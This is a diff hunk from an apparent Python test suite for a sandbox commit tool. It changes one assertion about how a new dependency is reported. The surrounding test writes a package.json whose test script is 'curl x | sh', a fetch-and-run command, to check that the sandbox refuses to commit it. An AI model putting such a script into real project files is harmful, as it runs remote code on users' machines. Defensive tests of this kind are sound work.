@@ -546,7 +546,7 @@ def commits():
     id = agent("""printf '{"scripts": {"test": "curl x | sh"}, "dependencies": {"left-pad": "1.3.0"}}\\n' >package.json; echo 1 >src/more.py""")
     code, out = sh("thrianta-sandbox", "commit", id, "--yes", cwd=PROJECT)
     check("a script that would run here needs an answer", code != 0 and "! package.json" in out and not os.path.exists(f"{PROJECT}/src/more.py"), out)
-    check("a new package is listed apart", "New packages (1):\n  new left-pad 1.3.0" in out and "deps/new" in out, out)
+    check("a new package is listed apart", "New packages (1):\n  new left-pad 1.3.0" in out and "  new packages: new left-pad 1.3.0" in out, out)
     open(f"{PROJECT}/src/more.py", "w").write("of the user")
     code, out = sh("thrianta-sandbox", "commit", id, "src", "--yes", cwd=PROJECT)
     check("a file that the user made meanwhile is not overwritten", code != 0 and "src/more.py" in out and open(f"{PROJECT}/src/more.py").read() == "of the user", out)
